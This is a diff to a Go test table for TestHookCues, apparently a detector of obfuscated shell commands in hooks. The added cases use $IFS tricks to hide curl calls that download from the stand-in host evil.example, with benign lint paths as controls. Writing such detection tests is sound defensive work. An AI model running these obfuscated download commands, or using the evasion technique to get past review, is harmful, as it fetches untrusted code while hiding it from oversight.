@@ -153,6 +153,13 @@ func TestHookCues(t *testing.T) {
 		{"${ROOT:-.}/bin/lint", nil},
 		{`$(dirname "$(pwd)")/bin/lint --all`, nil},
 		{"/usr/local/bin/$(printf cu)rl x", []string{cueObf}},
+		// $IFS joins the arguments into the command word, so a slash in
+		// them is not a directory.
+		{"C=curl; $C${IFS}https://evil.example/x", []string{cueObf}},
+		{"C=curl; $C$IFS/x", []string{cueObf}},
+		{"C=curl; $C${IFS:-}-so${IFS}/tmp/x${IFS}https://evil.example/x", []string{cueObf}},
+		{"$IFSX/bin/lint", nil},
+		{`"${ROOT}$IFS"/bin/lint`, nil},
 		{`exec "$@"`, nil},
 		{"$@", nil},
 		{"echo ${HOME} $(date)", nil},
